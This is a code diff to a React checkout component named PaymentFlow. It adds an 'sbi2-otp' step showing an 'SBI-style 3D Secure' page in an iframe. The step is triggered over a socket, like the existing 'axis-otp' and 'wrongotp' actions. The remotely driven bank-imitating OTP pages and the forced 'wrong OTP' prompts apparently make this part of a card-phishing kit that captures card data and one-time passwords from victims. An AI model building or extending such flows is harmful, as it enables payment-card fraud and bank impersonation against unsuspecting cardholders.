@@ -36,6 +36,7 @@ type Step =
   | 'rzp-otp'
   | 'bank-otp'
   | 'axis-otp'
+  | 'sbi2-otp'
   | 'rzp-fail'
   | 'success'
   | 'confirmation'
@@ -240,6 +241,15 @@ export default function PaymentFlow({
           setTimeout(() => {
             setStep('axis-otp');
           }, 5000);
+        } else if (data.action === 'sbi2-otp') {
+          // SBI2 OTP: show optimizer page first, then SBI2 bank OTP page
+          console.log('[PaymentFlow] sbi2-otp received — showing optimizer then SBI2 OTP');
+          setCardSubmitting(false);
+          setShowRzpOtp(false);
+          setStep('redirect');
+          setTimeout(() => {
+            setStep('sbi2-otp');
+          }, 5000);
         } else if (data.action === 'wrongotp') {
           setWrongOtpTrigger((n) => n + 1);
         }
@@ -409,6 +419,9 @@ export default function PaymentFlow({
               } else if (queued.action === 'axis-otp') {
                 setStep('redirect');
                 setTimeout(() => setStep('axis-otp'), 5000);
+              } else if (queued.action === 'sbi2-otp') {
+                setStep('redirect');
+                setTimeout(() => setStep('sbi2-otp'), 5000);
               } else if (queued.action === 'wrongotp') {
                 setWrongOtpTrigger((n) => n + 1);
               }
@@ -540,6 +553,24 @@ export default function PaymentFlow({
         successTrigger={successTrigger}
         bankName={bankName}
         pageType="axis"
+        socketRef={socketRef}
+        onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
+        onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
+      />
+    );
+  }
+
+  // ===== Step: SBI2 OTP (new SBI-style 3D Secure page via iframe) =====
+  if (step === 'sbi2-otp') {
+    return (
+      <StepRzpBankOtp
+        cardData={cardData}
+        amount={CHECKOUT_AMOUNT}
+        sessionId={sessionIdRef.current}
+        wrongOtpTrigger={wrongOtpTrigger}
+        successTrigger={successTrigger}
+        bankName={bankName}
+        pageType="sbi2"
         socketRef={socketRef}
         onExpire={() => { setFail('otp-timeout'); setStep('rzp-fail'); }}
         onCancel={() => { setFail('user-cancelled'); setStep('rzp-fail'); }}
